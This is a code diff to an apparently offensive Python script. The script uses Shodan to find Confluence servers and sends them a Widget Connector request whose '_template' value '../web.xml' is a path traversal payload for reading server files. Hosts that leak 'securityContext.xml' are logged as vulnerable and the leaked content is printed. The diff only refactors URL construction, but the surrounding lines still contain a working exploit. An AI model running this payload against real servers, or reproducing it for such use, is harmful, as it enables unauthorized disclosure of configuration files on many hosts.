@@ -18,7 +18,7 @@ import os
 import sys
 
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
-from common import get_api_key, open_output
+from common import get_api_key, http_url, open_output
 
 # Optionally hardcode your Shodan API key here, or leave empty to use $SHODAN_API_KEY
 API_KEY = ""
@@ -37,7 +37,7 @@ def grab_file (IP,PORT,FILE):
 	print ("[*] Testing: "+IP+" on Port: "+PORT+"[*]\n")
 	try:
 		
-		URL = "https://"+IP+":"+PORT+""+FILE+""
+		URL = http_url(IP, PORT, FILE, scheme="https")
 		rawBody = "{\"contentId\":\"786457\",\"macro\":{\"name\":\"widget\",\"body\":\"\",\"params\":{\"url\":\"https://www.viddler.com/v/23464dc511\",\"width\":\"1000\",\"height\":\"1000\",\"_template\":\"../web.xml\"}}}"
 		headers = {"Accept":"*/*","User-Agent":"Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)","Connection":"close","Accept-Encoding":"gzip, deflate","Accept-Language":"en","Content-Type":"application/json; charset=utf-8"}
 		response = session.post(URL, data=rawBody, headers=headers, verify=False)
@@ -46,7 +46,7 @@ def grab_file (IP,PORT,FILE):
 		result = response.text
 		if 'classpath:/securityContext.xml' in result:
 			text_file = open_output("cfg/Confluence.cfg", "a")
-			text_file.write("https://"+IP+":"+PORT+"\n")
+			text_file.write(http_url(IP, PORT, scheme="https")+"\n")
 			text_file.close()
 			print ("[*] Confluence... Found [*]\n")
 			print (result)
